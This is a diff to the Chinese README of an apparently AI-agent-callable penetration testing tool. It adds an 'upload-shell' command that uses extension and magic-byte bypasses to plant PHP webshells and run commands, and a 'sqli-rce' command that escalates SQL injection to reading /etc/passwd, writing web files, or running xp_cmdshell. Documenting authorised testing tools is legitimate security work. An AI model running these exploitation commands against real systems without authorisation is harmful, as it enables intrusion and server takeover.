@@ -8,7 +8,7 @@
 ```bash
 python main.py <command> [args]      # 命令结果输出结构化 JSON（含 _meta；JSONL 每行均有）
 python main.py --json doctor         # 装后自检：依赖/Kali/浏览器/OOB/目录权限
-python main.py list                  # 列出全部 96 条命令
+python main.py list                  # 列出全部 98 条命令
 python main.py --json manifest       # 命令契约（与 data/tools.json 同 schema）
 python -m tools.export_manifest      # 从运行时解析器再生成 data/tools.json
 python -m aimy_mcp.server            # MCP 接入（91 个可执行顶层命令 + 14 个 kali 子命令 = 105 工具）
@@ -33,6 +33,8 @@ python -m aimy_mcp.server            # MCP 接入（91 个可执行顶层命令 
 | 留言/评论/资料等写入点 | `xss-store` | `xss-cross-site-scripting/SKILL.md`（存储型） |
 | 邮件模板/报表名/昵称等模板字段 | `ssti-store` | `ssti-server-side-template-injection/SKILL.md`（存储型） |
 | 找到 swagger / api-docs | `api-surface` | `api-authorization-and-bola/SKILL.md` |
+| 有上传表单 / 上传接口 | `upload-shell` | `upload-insecure-files/SKILL.md`（利用，不只是检测） |
+| 已确认 SQLi，想拿文件或命令 | `sqli-rce` | `sqli-sql-injection/SKILL.md` + `reverse-shell-techniques/SKILL.md` |
 | ping 等命令执行点 | `cmdi` | `cmdi-command-injection/SKILL.md` |
 | 模板渲染点 | `ssti` | `ssti-server-side-template-injection/SKILL.md` |
 | 文件下载/路径参数 | `lfi` | `path-traversal-lfi/SKILL.md` |
@@ -136,6 +138,44 @@ python main.py --json crawl "http://TARGET/" --max-pages 20
 ```bash
 python main.py --json pointscan "http://TARGET/item?id=1&page=2" --all-params --points cookie --classes sqli
 ```
+
+## 从洞到访问（渗透链）
+
+检测命令只回答"有没有洞"；下面两条回答"能不能进"。判定全部用 oracle，不看状态码。
+
+### 上传 → WebShell → 验证执行
+
+```bash
+# 给页面地址，自动解析上传表单
+python main.py --json upload-shell "http://TARGET/profile"
+# 或直接给上传端点与字段名
+python main.py --json upload-shell "http://TARGET/upload" --param file --action "http://TARGET/upload"
+# 命中后顺手执行一条命令
+python main.py --json upload-shell "http://TARGET/upload" --param file --exec-cmd "id"
+```
+
+六种绕过逐个试：裸 `.php`、双扩展 `.php.jpg`、`.phtml`、`.php5`、`.pht`、`GIF89a` 魔术字节。
+落点从响应里提取（JSON url/path、HTML 链接），只在响应出现过目录名时才猜兜底路径。
+最后用 `?c=echo <随机marker>` 回显证明代码真的执行了——payload 里 marker 用字符串拼接，
+所以"存住了但没执行"返回原文时不命中，这是本命令与 `file-upload` 的核心区别。
+
+### SQLi → 文件读取 / 写马 / 命令执行
+
+```bash
+# 读文件（要求出现 root:x:0:0 之类的文件特征）
+python main.py --json sqli-rce "http://TARGET/item?id=1" --param id --mode read --path /etc/passwd
+
+# 写文件（必须能通过 HTTP 取回才算落地）
+python main.py --json sqli-rce "http://TARGET/item?id=1" --param id --mode write \
+  --write-path /var/www/html/aimy_x.php --fetch-base http://TARGET
+
+# 命令执行（MSSQL）
+python main.py --json sqli-rce "http://TARGET/item?id=1" --param id --mode cmd --dbms mssql
+```
+
+- `read`：UNION 通道带 `LOAD_FILE` / `pg_read_file` / `OPENROWSET`，判定要有文件特征
+- `write`：`INTO OUTFILE` / `DUMPFILE` 成功后必须 HTTP 取回；没有 web 根时只给 0.4 弱证据
+- `cmd`：先证 SQL 可延时（`WAITFOR 0s` vs `3s`），再跑 `xp_cmdshell` 用时间差确认
 
 ## 技能库
 
